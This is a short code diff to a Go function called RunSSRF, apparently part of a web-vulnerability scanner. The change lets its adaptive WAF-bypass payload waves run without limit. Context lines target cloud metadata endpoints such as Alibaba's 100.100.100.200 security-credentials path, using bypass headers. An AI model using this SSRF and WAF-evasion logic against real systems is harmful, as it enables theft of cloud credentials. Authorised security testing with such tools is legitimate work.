@@ -212,7 +212,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		}
 	}
 	if wafBlocked {
-		maxWaves := maxWaveCount(spec.AdaptiveWAFWaves, 1)
+		maxWaves := resolveSpecWaveCount(spec.AdaptiveWAFWaves, spec.UnlimitedWAFWaves, 1)
 		seenSSRF := map[string]bool{}
 		wafMetaTargets := []struct {
 			base    string
@@ -226,12 +226,15 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			{"http://100.100.100.200/latest/meta-data/", nil, []string{"instance-id", "ram/security-credentials", "owner-account-id"}, "alibaba"},
 		}
 		for wave := 0; wave < maxWaves; wave++ {
+			waveAdded := 0
 			for _, mt := range wafMetaTargets {
 				pSpec := spec
 				if len(mt.hdrs) > 0 {
 					pSpec = withBypassHeaders(spec, mt.hdrs)
 				}
-				for _, av := range adaptiveWAFPayloadsWave("ssrf", pSpec, token, mt.base, wave, seenSSRF) {
+				batch := adaptiveWAFPayloadsWave("ssrf", pSpec, token, mt.base, wave, seenSSRF)
+				waveAdded += len(batch)
+				for _, av := range batch {
 					st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, av, pSpec)
 					if st == http.StatusTooManyRequests {
 						rateLimited = true
